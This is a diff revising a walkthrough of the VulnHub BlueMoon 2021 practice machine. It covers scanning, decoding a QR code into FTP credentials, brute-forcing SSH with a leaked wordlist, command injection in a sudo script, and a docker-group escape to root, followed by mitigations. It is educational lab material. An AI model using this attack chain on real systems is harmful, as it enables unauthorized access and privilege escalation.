@@ -1,268 +1,243 @@
-# 🌙 BlueMoon 2021: Write-Up
-**Module:** System Hacking (Chapter 2, Week 3)  
-**Target:** BlueMoon: 2021 (VulnHub)  
+# BlueMoon 2021 — VulnHub Walkthrough
+
+*⭐ Documented for academic research and controlled penetration testing environments.*
+
+**Target:** [BlueMoon 2021 (VulnHub)](https://www.vulnhub.com/entry/bluemoon-2021,679/)
+**Goal:** Gain root access and capture the flags.
+**Environment:** BlueMoon imported into VirtualBox, attached to the Host-Only network (`VirtualBox Host-Only Ethernet Adapter`, `192.168.56.0/24`) alongside a Kali Linux attacker VM on the same network.
 
 ---
 
-## 🎯 Target Overview
+## 1. Reconnaissance
 
-| Parameter | Assignment Details |
-| :--- | :--- |
-| **Target IP** | `192.168.56.103` |
-| **Network Subnet** | `192.168.56.0/24` |
-| **Assessment Type** | Boot-to-Root Penetration Test |
-| **Objective** | Gain initial access, escalate to root, and capture all flags. |
+With both VMs on the same host-only network, an ARP scan was run to identify the target's IP address among the hosts on the subnet.
 
----
+Known hosts on the network: `192.168.56.1` (gateway), `192.168.56.100` (DHCP server). A third host, `192.168.56.103`, was identified as the BlueMoon target.
 
-# 🔍 Phase 1: Network Reconnaissance
-
-The engagement began with identifying the live target on the local VirtualBox network to establish the attack surface.
-
-**Host Discovery Scan:**
-``` bash
-nmap -sn 192.168.56.0/24*
-```
-
-Result:
-``` bash
-Starting Nmap 7.95 ( [https://nmap.org](https://nmap.org) ) 
-Nmap scan report for 192.168.56.103
-Host is up (0.00067s latency).
-```
----
-
-# 🔍 Phase 2: Scanning & Service Enumeration
-
-A comprehensive TCP port scan was executed to detect running services, open ports, and service version numbers for vulnerability mapping.
-
-**Aggressive Service Scan:**
-``` bash
-nmap -p- -sV -sC -Pn 192.168.56.103
-```
-
-**Discovered Services:**
-| Port  | Service  | Version
- | ------| ---------|--------
- | 21    | FTP      | vsftpd 3.0.3
- | 22    | SSH      | OpenSSH 7.9p1 Debian 10+deb10u2 (protocol 2.0)
- | 80    | HTTP    | Apache httpd 2.4.38 ((Debian))
+<img src="screenshots/01-arp-scan-target-identification.png" width="650">
 
 ---
 
- # 🔍 Phase 3: Exploitation & Gaining Access
+## 2. Scanning
 
- ## Web Enumeration
+A full service and version scan was run against the target to enumerate open ports and identify running services:
 
- Navigating to port 80 revealed a default web page. To uncover hidden directories, a brute-force directory traversal was performed.
-
- ``` bash
-http://192.168.56.103
 ```
-<img src="BLUEMOON1.png">
-
-
-**Directory Brute Force**
- ``` bash
-gobuster dir -u [http://192.168.56.103](http://192.168.56.103) -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+nmap -sC -sV -Pn -vv 192.168.56.103
 ```
-Result:
-Hidden resources were discovered, including a page containing a **QR code.**
+
+**Result:** Three open ports were found:
+
+| Port | Service | Version |
+|------|---------|---------|
+| 21/tcp | FTP | vsftpd 3.0.3 |
+| 22/tcp | SSH | OpenSSH 7.9p1 (Debian) |
+| 80/tcp | HTTP | Apache 2.4.38 (Debian), title "BlueMoon:2021" |
+
+<img src="screenshots/02-nmap-service-scan.png" width="650">
 
 ---
 
-## QR Code Analysis
-<img src="QRcode.png">
+## 3. Enumeration
 
-<img src="FTP.png">
+### 3.1 FTP
 
-Using the credentials derived from the QR code, an authenticated FTP session was established.
+Anonymous FTP login was attempted first, since it is a common misconfiguration, but was explicitly denied — ruling out that path early.
 
-## FTP Access
-
-``` bash
+```
 ftp 192.168.56.103
 ```
 
-List files:
+<img src="screenshots/03-ftp-anonymous-denied.png" width="500">
 
-``` bash
-ls
+### 3.2 Web Server — Page Source
+
+The homepage was inspected directly for clues before brute-forcing directories. The HTML source referenced two hidden, dot-prefixed image files — `.blue.jpg` and `.starts.jpeg` — which are not listed by default directory scans and suggested something was deliberately hidden.
+
+```
+curl http://192.168.56.103/index.html
 ```
 
-Files discovered:
+<img src="screenshots/04-page-source-hints.png" width="650">
 
-``` bash
-information.txt
-p_lists.txt
+### 3.3 Web Server — Directory Brute Force
+
+A directory scan with the DirBuster **small** wordlist returned nothing beyond what was already known:
+
+```
+gobuster dir -u http://192.168.56.103 --wordlist /usr/share/dirbuster/wordlists/directory-list-2.3-small.txt
 ```
 
-Download files:
+<img src="screenshots/05-gobuster-small-wordlist.png" width="650">
 
-``` bash
-get information.txt
+Adding common file extensions (`php,html,txt`) to the same small wordlist only surfaced the default `index.html`:
+
+```
+gobuster dir -u http://192.168.56.103 --wordlist /usr/share/dirbuster/wordlists/directory-list-2.3-small.txt -x php,html,txt
+```
+
+<img src="screenshots/06-gobuster-small-wordlist-ext.png" width="650">
+
+Since the small list was insufficient, the scan was repeated with the larger DirBuster **medium** wordlist. This uncovered a hidden path, `/hidden_text`, that the smaller list had missed:
+
+```
+gobuster dir -u http://192.168.56.103 -x php,txt,html --wordlist /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt
+```
+
+<img src="screenshots/07-gobuster-medium-wordlist-hidden_text.png" width="650">
+
+### 3.4 Steganography Check (Dead End)
+
+Before pursuing `/hidden_text`, the two dot-prefixed images referenced in the page source (`.blue.jpg`, `.starts.jpeg`) were investigated as a possible steganography lead, since `steghide` reported embedded-data capacity for both files. `stegseek` was run against `.blue.jpg` using the `rockyou.txt` wordlist, and `steghide` was tried directly against `.starts.jpeg`; neither produced a valid passphrase. This path was ruled out as a decoy, and investigation continued through `/hidden_text` instead.
+
+```
+stegseek .blue.jpg /usr/share/wordlists/rockyou.txt
+steghide info .starts.jpeg
+```
+
+<img src="screenshots/09-steganography-dead-end.png" width="650">
+
+### 3.5 Hidden Page and QR Code
+
+Visiting `/hidden_text` returned a "Maintenance" page linking to an image, `.QR_C0d3.png`:
+
+```
+curl http://192.168.56.103/hidden_text
+```
+
+<img src="screenshots/08a-hidden_text-page-source.png" width="650">
+<img src="screenshots/08b-hidden_text-page-source.png" width="500">
+
+The image was downloaded and decoded as a QR code:
+
+```
+curl http://192.168.56.103/.QR_C0d3.png -O
+sudo apt install zbar-tools -y
+zbarimg .QR_C0d3.png
+```
+
+**Result:** The QR code decoded to a shell script embedding FTP credentials:
+
+```
+USER: userftp
+PASSWORD: ftpp@ssword
+```
+
+<img src="screenshots/10-qr-decode-credentials.png" width="500">
+
+---
+
+## 4. Gaining Access
+
+### 4.1 FTP Login
+
+Logging into FTP with the decoded credentials gave access to two files, which were downloaded and read:
+
+```
+ftp 192.168.56.103
+# user: userftp / pass: ftpp@ssword
 get p_lists.txt
+get information.txt
 ```
 
-Exit FTP:
+`p_lists.txt` is a password wordlist:
 
-``` bash
-exit
+<img src="screenshots/11-ftp-password-list.png" width="400">
+
+`information.txt` is a message addressed to a user named **robin**, confirming that one of the passwords in the list belongs to that account:
+
+<img src="screenshots/12-ftp-information-txt.png" width="650">
+
+### 4.2 SSH Brute Force
+
+With a confirmed username (`robin`) and a small, targeted password list, Hydra was used to brute-force the SSH service rather than a generic wordlist — a much faster and more targeted approach given the information gathered:
+
+```
+hydra -l robin -P p_lists.txt 192.168.56.103 ssh
 ```
 
----
+**Result:** Valid credentials were found:
 
-## File Analysis
-
-Exit FTP:
-
-``` bash
-cat information.txt
-cat p_lists.txt
 ```
-Result (information.txt):
-``` bash
-cat information.txt
-
-Hello robin ...!
-    
-    I'm Already Told You About Your Password Weekness. I will give a Password list. you May Choose Anyone of The Password.
+user: robin
+pass: k4rv3ndh4nh4ck3r
 ```
 
-Result (p_lists.txt):
-``` bash
-cat p_lists.txt 
-h4ck3rp455wd
-4dm1n
-Pr0h4ck3r
-5cr1ptk1dd3
-pubgpr0pl4yer
-H34d5h00t3r
-p@ssw0rd
-@@d1dn0tf1nd
-J4ck_5p4rr0w
-c4pt10n_jack
-D0veC4m3r0n
-f1nnb4l0r
-r0manr3ing5
-s3thr0lin5
-Demonk1ng
-R4ndy0rton
-Big_sh0w
-j0hnc3na
-5tr0ngp@ssw0rd
-S4br1n4
-4nnlyn
-C4rp3nt3r
-K0fiKing5t0n
-chNAMPIN
-Herr0lins
-G0palT0p3r
-Log3shDriv3r
-k4rv3ndh4nh4ck3r
-P0nmuGunth0n
-Shank3rD3v
-KishorMilkV4n
-S4th15hR4cer
+<img src="screenshots/13-hydra-ssh-crack.png" width="650">
+
+Logging in via SSH as robin confirmed access and retrieved the first flag:
+
 ```
-
-Findings:
-
-``` bash
--   `information.txt` -- message for user robin
--   `p_lists.txt` -- password list
-```
-
----
-
-## SSH Brute Force
-With a known username **robin** and a targeted password list (p_lists.txt), Metasploit was utilized to brute-force the SSH service.
-
-``` bash
-msfconsole
-use auxiliary/scanner/ssh/ssh_login
-set RHOSTS 192.168.56.103
-set USERNAME robin
-set PASS_FILE p_lists.txt
-run
-```
-
-Cracked Credentials: **robin** : **k4rv3ndh4nh4ck3r
-
-## Initial Foothold
-Access was secured via SSH, and the first objective was completed.
-
-``` bash
 ssh robin@192.168.56.103
 cat user1.txt
 ```
 
-``` bash
-🚩 User 1 Flag: Fl4g{u5er1r34ch3d5ucc355fully}
+<img src="screenshots/14-user-flag-access.png" width="500">
+
+---
+
+## 5. Privilege Escalation
+
+Robin's sudo permissions were checked for any misconfigured privileges:
+
+```
+sudo -l
 ```
 
-# ⬆️ Phase 4: Privilege Escalation
-## Horizontal escalation (robin → jerry)
-System enumeration revealed a custom executable named **fedback.sh** inside the **project** directory. Checking user privileges (**sudo -l**) confirmed that **robin** could execute this script as the user **jerry** without a password.
+**Result:** Robin can run `/home/robin/project/feedback.sh` as the user **jerry**, with no password required:
 
-``` bash
+```
+(jerry) NOPASSWD: /home/robin/project/feedback.sh
+```
+
+<img src="screenshots/15-sudo-l-privilege.png" width="650">
+
+Running the script revealed an interactive "feedback" prompt that takes unsanitized user input:
+
+```
 sudo -u jerry ./feedback.sh
 ```
 
-The script prompted for user input but lacked sanitization. By injecting an OS command into the prompt, a shell was spawned under the **jerry** account.
+<img src="screenshots/16-feedback-sh-exploit.png" width="500">
 
-**Payload Injection:**
-``` bash
-Enter Your Name: alya
-Enter Your Feedback: /bin/bash
+Supplying `/bin/bash` as input broke out of the script's intended flow, since the script passes its input straight to an execution function without validation — a classic OS command injection flaw. This spawned an interactive shell running as **jerry**:
+
 ```
-
-Verify user and retrieve the second flag:
-``` bash
 whoami
-cd /home/jerry
+python3 -c 'import pty; pty.spawn("/bin/bash")'
 cat user2.txt
 ```
-Result:
-🚩 User 2 Flag: Successfully retrieved `user2.txt` from `/home/jerry`.
 
+Enumerating jerry's group memberships showed membership in the **docker** group — functionally equivalent to root, since a container launched with the host filesystem mounted can be used to escape to the host as root. ([Reference: GTFOBins – docker](https://gtfobins.github.io/gtfobins/docker/))
 
-## Vertical Escalation (jerry → root)
-Checking the group ID assignments (id) for `jerry` revelaed membership in the **docker** group (`gid 114`). This security misconfiguration allows a user to mount the host's root filesystem into a container, effectively granting root privileges.
-
-**Docker Breakout Payload:**
-``` bash
-docker images
+```
+id
 docker run -v /:/mnt --rm -it alpine chroot /mnt sh
 ```
-This command mounted the host's `/` directory to `mnt` inside a locally cached Alpine container and dropped the session into a root shell.
 
-``` bash
-whoami
+This mounted the host's root filesystem into a container and chrooted into it, granting a root shell on the host itself.
+
+---
+
+## 6. Root Access
+
+With root access confirmed via the Docker group escalation, the final flag was retrieved:
+
+```
 cd /root
 cat root.txt
 ```
 
-## 🏆 Root Flag
+🏆 **Root Flag:** `Fl4g{r00t-H4ckTh3P14n3t0nc34g41n}`
 
-`Fl4g{r00t-H4ckTh3P14n3t0nc34g41n}`
+---
 
-# 🛡️ Phase 5: Threat Mitigation & Defense
-To secure this system against similar attack vectors, the following remediations are recommended:
+## Mitigations
 
 - **Remove Sensitive Data:** Never store QR codes, password lists, or configuration hints (`information.txt`) on publicly accessible or low-security FTP servers.
 - **Input Sanitization:** Custom scripts (`feedback.sh`) must validate and sanitize all user input before passing it to system execution functions to prevent OS Command Injection.
 - **Principle of Least Privilege:** Standard users must be removed from the `docker` group, as it is functionally equivalent to granting passwordless root access via volume mounting.
 
-## 🛠️ Tools Used
+---
 
- | Tool        | Purpose
- | ------------| -----------------------
- | Nmap        | Network mapping and service version detection.
- | Gobuster    | Brute-forcing hidden directories and web assets.
- | Metasploit  | Automating the SSH dictionary attack.
- | FTP         | File retrieval
- | Docker      | Exploiting container socket permissions for root breakout.
-
-------------------------------------------------------------------------
 *⭐ Documented for academic research and controlled penetration testing environments.*
